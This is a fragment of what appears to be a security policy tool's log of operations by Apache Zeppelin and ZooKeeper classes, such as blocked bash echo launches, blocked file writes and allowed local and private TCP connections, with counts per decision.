+  1 x Start bash for PEER HERE | BLOCK COMMAND_GRAMMAR OUTSIDE | org.apache.commons.exec.launcher.Java13CommandLauncher
+      [bash, -c, echo 'hello']
+      decided by: echo '
+  3 x Start bash for PEER HERE | BLOCK RUN_SCRIPT OUTSIDE | org.apache.commons.exec.launcher.Java13CommandLauncher
+      [bash, -c, echo 'zeppelin']
+      decided by: echo 'zeppelin'
+  5 x UseFile WRITE UNSERVED for PEER HERE | BLOCK WRITE_CODE OUTSIDE | org.apache.commons.io.IOUtils
+      [/tmp/pythonN/zeppelin_context.py, # # Licensed to the Apache Software Foundation (ASF) under one or more # contributor license agreements. ...
+      decided by: print(
+
+ordinary/zookeeper: 498 of 37609 operations, 274 kinds, notices 219 breakages
+  Connect ALLOW 103, Evaluate ALLOW 2, Load ALLOW 2, Resolve ALLOW 29, Start ALLOW 7, UseFile ALLOW 355
+  5 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.zookeeper.client.FourLetterWordMain
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.zookeeper.server.quorum.Learner
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1:N
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.zookeeper.server.quorum.QuorumCnxManager
+      [tcp://N.0.0.1:N]
+      decided by: N.0.0.1
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE |
+      [tcp://N.17.0.2:N]
+      decided by: N.17.0.2
+  2 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE | com.sun.jmx.remote.internal.PRef
+      [tcp://N.17.0.2:N]
+      decided by: N.17.0.2
